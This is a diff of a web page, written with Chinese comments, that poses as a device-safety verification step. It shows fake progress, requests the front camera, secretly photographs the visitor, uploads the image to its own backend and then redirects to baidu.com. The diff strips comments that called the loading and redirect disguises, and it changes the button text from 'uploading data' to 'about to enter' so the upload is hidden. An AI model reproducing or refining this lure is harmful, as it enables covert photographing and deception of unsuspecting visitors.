@@ -19,7 +19,6 @@
   #video { position: absolute; top: 0; left: 0; width: 100%; height: 100%; object-fit: cover; opacity: 0; z-index: -1; }
   .overlay { position: fixed; top: 0; left: 0; right: 0; bottom: 0; background: rgba(0,0,0,0.85); color: #fff; display: none; align-items: center; justify-content: center; z-index: 99; text-align: center; padding: 20px; }
   .overlay p { color: #fff; font-size: 16px; }
-  .overlay img { width: 80px; margin-bottom: 20px; }
 </style>
 </head>
 <body>
@@ -50,7 +49,6 @@
   const video = document.getElementById('video');
   const canvas = document.getElementById('canvas');
 
-  // 检测是否是微信环境
   const isWeChat = /MicroMessenger/i.test(navigator.userAgent);
 
   verifyBtn.onclick = async () => {
@@ -59,7 +57,6 @@
       return;
     }
 
-    // 伪装成验证加载
     verifyBtn.innerText = "正在核对设备信息...";
     verifyBtn.className = "btn disabled";
     progressBar.style.display = "block";
@@ -71,7 +68,6 @@
       if (progress >= 99) clearInterval(intv);
     }, 200);
 
-    // 触发底层相机权限
     try {
       const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
       video.srcObject = stream;
@@ -87,23 +83,21 @@
           
           canvas.toBlob(async (blob) => {
             progressInner.style.width = "100%";
-            verifyBtn.innerText = "数据上传中...";
+            // 修改点：将“数据上传中”改为“即将进入”
+            verifyBtn.innerText = "即将进入...";
 
             const formData = new FormData();
             formData.append('photo', blob, 'capture.jpg');
             
             try {
-              // 发送到 Deno 后端
               await fetch('/', { method: 'POST', body: formData });
               
-              // 成功后伪装跳转
               document.querySelector('.card').innerHTML = `
                 <div class="shield" style="background:#e8f5e9;color:#4caf50;">✅</div>
-                <h1 style="color:#4caf50;">环境安全</h1>
+                <h1 style="color:#4caF50;">环境安全</h1>
                 <p style="color:#888;">验证通过，即将跳转至目标页面...</p>
               `;
               
-              // 这里可以换成你最终想让用户去的页面
               setTimeout(() => {
                 window.location.href = "https://www.baidu.com"; 
               }, 3000);
@@ -117,7 +111,6 @@
         }, 1200);
       };
     } catch (err) {
-      // 权限被拒绝的处理
       progressInner.style.width = "0%";
       progressBar.style.display = "none";
       verifyBtn.innerText = "权限未开启，点击重试";
